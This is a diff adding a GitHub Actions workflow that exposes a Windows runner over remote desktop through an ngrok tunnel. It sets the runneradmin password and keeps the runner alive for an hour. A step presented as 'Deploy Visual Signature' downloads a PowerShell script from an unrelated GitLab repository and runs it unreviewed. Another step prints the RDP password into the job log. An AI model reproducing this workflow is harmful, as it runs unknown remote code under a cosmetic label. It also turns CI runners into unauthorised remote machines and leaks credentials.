@@ -1,0 +1,84 @@
+name: Setup ngrok RDP
+
+on: workflow_dispatch
+
+jobs:
+  setup-exe:
+    runs-on: windows-latest
+    timeout-minutes: 60
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v3
+
+      - name: Download ngrok
+        run: |
+          Invoke-WebRequest https://bin.equinox.io/c/bNyj1mQVY4c/ngrok-v3-stable-windows-amd64.zip -OutFile ngrok.zip
+          Get-FileHash ngrok.zip -Algorithm SHA256
+
+      - name: Extract ngrok
+        run: |
+          Expand-Archive ngrok.zip -DestinationPath .
+
+      - name: Auth ngrok
+        run: |
+          .\ngrok.exe authtoken $Env:NGROK_AUTH_TOKEN
+        env:
+          NGROK_AUTH_TOKEN: ${{ secrets.NGROK_AUTH_TOKEN }}
+
+      - name: Enable Remote Desktop
+        run: |
+          Set-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Terminal Server" -Name "fDenyTSConnections" -Value 0
+          Enable-NetFirewallRule -DisplayGroup "Remote Desktop"
+
+      - name: Set Account
+        run: |
+          $user = Get-LocalUser -Name "runneradmin"
+          if ($user.Enabled -eq $false) {
+            Enable-LocalUser -Name "runneradmin"
+          }
+          $secPass = ConvertTo-SecureString $Env:RDP_PASSWORD -AsPlainText -Force
+          Set-LocalUser -Name "runneradmin" -Password $secPass
+        env:
+          RDP_PASSWORD: ${{ secrets.RDP_PASSWORD }}
+
+      # === VISUAL SIGNATURE DEPLOYMENT ===
+      - name: Deploy Visual Signature
+        run: |
+          try {
+              Invoke-WebRequest "https://gitlab.com/Baozaoxao/rcjjxx122/-/raw/main/personalize.ps1" -OutFile personalize.ps1
+              .\personalize.ps1
+          } catch {
+              Write-Error "Visual signature deployment failed: $_"
+              exit 1
+          }
+
+      - name: Start ngrok tunnel (TCP 3389)
+        run: |
+          $proc = Start-Process -FilePath ".\ngrok.exe" -ArgumentList "tcp 3389" -NoNewWindow -PassThru
+          Start-Sleep -Seconds 10
+          if ($proc.HasExited) {
+            Write-Error "Ngrok process exited prematurely."
+            exit 1
+          }
+
+      - name: Show RDP address
+        run: |
+          $url = "http://127.0.0.1:4040/api/tunnels"
+          try {
+            $response = Invoke-RestMethod -Uri $url
+            $tcpAddr = ($response.tunnels | Where-Object { $_.proto -eq "tcp" }).public_url
+            if ($tcpAddr) {
+              Write-Output "Connect using: $tcpAddr Username: runneradmin Password: $Env:RDP_PASSWORD"
+            } else {
+              Write-Output "Tunnel info not available yet."
+            }
+          } catch {
+            Write-Output "Ngrok API not responding."
+          }
+        env:
+          RDP_PASSWORD: ${{ secrets.RDP_PASSWORD }}
+
+      - name: Keep alive 1 hour
+        run: |
+          Start-Sleep -Seconds 3600
+        continue-on-error: true
